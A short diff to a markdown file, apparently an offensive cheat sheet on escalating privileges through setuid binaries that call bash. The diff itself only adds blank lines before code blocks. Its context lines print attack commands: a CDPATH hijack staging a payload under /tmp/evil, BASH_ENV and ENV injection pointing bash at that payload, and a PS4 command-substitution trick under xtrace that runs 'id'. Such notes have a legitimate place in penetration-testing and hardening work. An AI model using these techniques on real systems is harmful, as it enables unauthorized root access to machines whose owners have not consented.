@@ -26,6 +26,7 @@ strings /path/to/setuid-binary | grep "bash -"  # absence of -p = vulnerable
 ```
 
 **A: CDPATH hijack** (script uses `cd relativeDir`):
+
 ```bash
 mkdir -p /tmp/evil/targetdir
 cat > /tmp/evil/payload << 'EOF'
@@ -37,6 +38,7 @@ export CDPATH=/tmp/evil
 ```
 
 **B: BASH_ENV / ENV injection:**
+
 ```bash
 export BASH_ENV=/tmp/evil/payload
 export ENV=/tmp/evil/payload
@@ -44,6 +46,7 @@ export ENV=/tmp/evil/payload
 ```
 
 **C: PS4 + xtrace** (script uses `bash -x` or `set -x`):
+
 ```bash
 export PS4='$(id > /tmp/proof) '
 export BASH_XTRACEFD=1
